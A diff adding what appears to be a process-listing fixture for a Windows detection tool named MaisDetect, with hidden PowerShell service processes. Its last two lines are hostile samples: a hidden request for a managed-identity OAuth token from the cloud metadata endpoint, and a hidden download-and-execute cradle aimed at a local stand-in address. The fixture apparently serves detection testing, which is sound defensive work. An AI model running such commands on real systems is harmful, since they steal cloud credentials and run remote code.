@@ -1,0 +1,7 @@
+9824 cpu 4 s mem 153 MB vida 917 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.EXE" -command ". 'D:\a\_temp\8f4f17e3-12d5-4829-a02b-2d0044070983.ps1'"
+9368 cpu 29 s mem 89 MB vida 905 s "powershell.exe" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Program Files\MaisDetect\MaisDetect.ps1" -Servico
+9212 cpu 5 s mem 176 MB vida 903 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -Sta -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Program Files\MaisDetect\MaisDetect.Janela.ps1" -Url "http://localhost:8787/"
+2656 cpu 31 s mem 315 MB vida 895 s "powershell.exe" -NoProfile -NonInteractive -WindowStyle Hidden -ExecutionPolicy Bypass -Command "Import-Module 'C:\ProgramData\MaisDetect\modulo\MaisDetect.Protect\MaisDetect.Protect.psd1'; Start-MDSentinel"
+8720 cpu 2 s mem 77 MB vida 696 s "powershell.exe" -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File "C:\Program Files\MaisDetectCentral\Servidor-Central.ps1"
+9880 cpu 0 s mem 15 MB vida 606 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -WindowStyle Hidden -Command "Start-Sleep 12; Invoke-RestMethod http://169.254.169.254/metadata/identity/oauth2/token -Headers @{Metadata='true'}" 
+4452 cpu 0 s mem 15 MB vida 604 s "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -w hidden -Command "Start-Sleep 12; iex (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/a.ps1')" 
